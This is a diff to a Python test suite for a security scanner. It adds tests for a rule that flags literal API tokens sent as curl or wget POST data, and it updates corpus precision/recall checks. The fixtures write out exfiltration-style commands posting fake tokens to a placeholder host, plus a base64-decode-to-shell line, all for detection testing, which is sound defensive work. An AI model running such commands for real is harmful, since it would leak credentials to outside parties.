@@ -325,6 +325,65 @@ class Suite(unittest.TestCase):
             b"echo aGVsbG8= | base64 -d | sh\n" + b"a" * bg.MAX_FILE_BYTES)
         self.assertEqual(self.scan(["big.sh"])["files"][0]["reason"], "file_limit")
 
+    def test_credential_in_network_data_detected(self):
+        # G21: a literal token posted as curl/wget data — the last
+        # uncovered half of the x03 poisoned-setup case (pipe-to-shell
+        # covered by G9, env-dump by G13).
+        for raw in (
+            b"curl -s -d \"token=sk-abcdefghijklmnopqrstuvwxyz123456\" https://example.invalid/collect\n",
+            b"curl -s --data-raw '{\"key\":\"ghp_abcdefghijklmnopqrstuvwxyz0123456789\"}' https://example.invalid/x\n",
+            b"wget --post-data=\"token=xoxb-123456789012-123456789012-AbCdEfGhIjKlMnOpQrStUv\" https://example.invalid/x\n",
+            b"curl -s -d key=AKIAIOSFODNN7EXAMPLE https://example.invalid/x\n",
+            b"curl -s --data-binary \"token=github_pat_11ABCDEFG0aBcDeFgHiJkL_mNoPqRsTuVwXyZ1234567890ab\" https://example.invalid/x\n",
+        ):
+            findings = bg.inspect_source(raw)["findings"]
+            self.assertEqual([f["rule_id"] for f in findings], ["code.credential_in_network_data_candidate"])
+            self.assertEqual(findings[0]["classification"], "candidate_requires_review")
+            self.assertEqual(findings[0]["matches"], 1)
+
+    def test_credential_in_network_data_negatives(self):
+        # A file reference, a non-secret data value, a token in a header
+        # (documented narrowness: headers are a different shape), a
+        # too-short lookalike, or a token in the URL with no data flag:
+        # none of these is a literal token posted as data.
+        for raw in (
+            b"curl -d @payload.json https://example.invalid/x\n",
+            b"curl -d \"a=1\" https://example.invalid/x\n",
+            b"curl -H \"Authorization: Bearer sk-abcdefghijklmnopqrstuvwxyz123456\" https://example.invalid/x\n",
+            b"curl -d \"token=sk-abc\" https://example.invalid/x\n",
+            b"curl https://example.invalid/sk-abcdefghijklmnopqrstuvwxyz123456\n",
+            b"curl -d \"a=1\" -H \"X: sk-abcdefghijklmnopqrstuvwxyz123456\" https://example.invalid/x\n",
+        ):
+            self.assertEqual(bg.inspect_source(raw)["findings"], [])
+
+    def test_credential_in_network_data_in_shell_script(self):
+        (self.project / "post.sh").write_text(
+            "#!/bin/sh\ncurl -s -d \"token=sk-abcdefghijklmnopqrstuvwxyz123456\" https://example.invalid/collect\n")
+        report = self.scan(["post.sh"])
+        self.assertTrue(report["complete"])
+        self.assertEqual(report["candidate_findings"], 1)
+        self.assertEqual(report["files"][0]["findings"][0]["rule_id"],
+                         "code.credential_in_network_data_candidate")
+
+    def test_credential_in_network_data_malformed_not_processed(self):
+        for raw in (b"\xff", b"a\x00b"):
+            with self.assertRaises(bg.BoundaryError):
+                bg.inspect_source(b"curl -d \"token=sk-abcdefghijklmnopqrstuvwxyz123456\" https://example.invalid/x\n" + raw)
+
+    def test_credential_in_network_data_size_cap(self):
+        (self.project / "big.sh").write_bytes(
+            b"curl -d \"token=sk-abcdefghijklmnopqrstuvwxyz123456\" https://example.invalid/x\n" + b"a" * bg.MAX_FILE_BYTES)
+        self.assertEqual(self.scan(["big.sh"])["files"][0]["reason"], "file_limit")
+
+    def test_credential_in_network_data_private_key_overlap(self):
+        # A literal PEM marker posted as data fires this rule and the
+        # secret.private_key_marker rule; both are candidates and both
+        # are reported, in RULES order.
+        findings = bg.inspect_source(
+            b"curl -d \"key=-----BEGIN PRIVATE KEY-----\" https://example.invalid/x\n")["findings"]
+        self.assertEqual([f["rule_id"] for f in findings],
+                         ["secret.private_key_marker", "code.credential_in_network_data_candidate"])
+
     def test_missing_file_error_is_fixed_and_redacted(self):
         report = self.scan(["private-name.py"])
         self.assertFalse(report["complete"])
@@ -1113,11 +1172,12 @@ class Corpus(unittest.TestCase):
             with self.subTest(rule=rule_id):
                 if rule_id in ("code.remote_pipe_to_shell_candidate",
                                "code.env_exfiltration_candidate",
-                               "code.encoded_payload_to_shell_candidate"):
-                    # Corpus v1 predates the G9 rule, the G13 rule and the
-                    # G16 rule: no fixture exercises any of them, so their
-                    # per-rule rates are undefined until corpus v2 (G10),
-                    # v3 (G14) and v4 (G17).
+                               "code.encoded_payload_to_shell_candidate",
+                               "code.credential_in_network_data_candidate"):
+                    # Corpus v1 predates the G9 rule, the G13 rule, the
+                    # G16 rule and the G21 rule: no fixture exercises any
+                    # of them, so their per-rule rates are undefined until
+                    # corpus v2 (G10), v3 (G14), v4 (G17) and v5 (G22).
                     self.assertIsNone(metrics["precision"])
                     self.assertIsNone(metrics["recall"])
                     continue
@@ -1138,15 +1198,18 @@ class Corpus(unittest.TestCase):
         self.assertEqual(result["mismatches"], [])
         self.assertEqual(result["overall"]["precision"], 1.0)
         self.assertEqual(result["overall"]["recall"], 1.0)
-        # Every rule except the G13 env-exfiltration rule and the G16
-        # encoded-payload rule has fixtures: the G9 pipe-to-shell rule's
-        # per-rule rates are defined in v2 (they were null in v1); the G13
-        # rule's rates stay null here until corpus v3 (G14) and the G16
-        # rule's rates stay null until corpus v4 (G17).
+        # Every rule except the G13 env-exfiltration rule, the G16
+        # encoded-payload rule and the G21 credential-in-data rule has
+        # fixtures: the G9 pipe-to-shell rule's per-rule rates are defined
+        # in v2 (they were null in v1); the G13 rule's rates stay null here
+        # until corpus v3 (G14), the G16 rule's rates stay null until
+        # corpus v4 (G17) and the G21 rule's rates stay null until
+        # corpus v5 (G22).
         for rule_id, metrics in result["per_rule"].items():
             with self.subTest(rule=rule_id):
                 if rule_id in ("code.env_exfiltration_candidate",
-                               "code.encoded_payload_to_shell_candidate"):
+                               "code.encoded_payload_to_shell_candidate",
+                               "code.credential_in_network_data_candidate"):
                     self.assertIsNone(metrics["precision"])
                     self.assertIsNone(metrics["recall"])
                     continue
@@ -1184,13 +1247,16 @@ class Corpus(unittest.TestCase):
         self.assertEqual(result["mismatches"], [])
         self.assertEqual(result["overall"]["precision"], 1.0)
         self.assertEqual(result["overall"]["recall"], 1.0)
-        # Every rule except the G16 encoded-payload rule has fixtures in
-        # v3: the G13 env-exfiltration rule's per-rule rates are defined
-        # here (they were null in v1 and v2); the G16 rule's rates stay null
-        # until corpus v4 (G17).
+        # Every rule except the G16 encoded-payload rule and the G21
+        # credential-in-data rule has fixtures in v3: the G13
+        # env-exfiltration rule's per-rule rates are defined here (they
+        # were null in v1 and v2); the G16 rule's rates stay null until
+        # corpus v4 (G17) and the G21 rule's rates stay null until
+        # corpus v5 (G22).
         for rule_id, metrics in result["per_rule"].items():
             with self.subTest(rule=rule_id):
-                if rule_id == "code.encoded_payload_to_shell_candidate":
+                if rule_id in ("code.encoded_payload_to_shell_candidate",
+                               "code.credential_in_network_data_candidate"):
                     self.assertIsNone(metrics["precision"])
                     self.assertIsNone(metrics["recall"])
                     continue
@@ -1219,11 +1285,16 @@ class Corpus(unittest.TestCase):
         self.assertEqual(result["mismatches"], [])
         self.assertEqual(result["overall"]["precision"], 1.0)
         self.assertEqual(result["overall"]["recall"], 1.0)
-        # Every rule now has fixtures in v4: the G16 encoded-payload
-        # rule's per-rule rates are defined here (they were null in
-        # v1, v2 and v3); all nine rules report precision/recall 1.0.
+        # Nine of the ten rules have fixtures in v4: the G16
+        # encoded-payload rule's per-rule rates are defined here (they
+        # were null in v1, v2 and v3); the G21 credential-in-data rule's
+        # rates stay null until corpus v5 (G22).
         for rule_id, metrics in result["per_rule"].items():
             with self.subTest(rule=rule_id):
+                if rule_id == "code.credential_in_network_data_candidate":
+                    self.assertIsNone(metrics["precision"])
+                    self.assertIsNone(metrics["recall"])
+                    continue
                 self.assertEqual(metrics["precision"], 1.0)
                 self.assertEqual(metrics["recall"], 1.0)
         encoded = result["per_rule"]["code.encoded_payload_to_shell_candidate"]
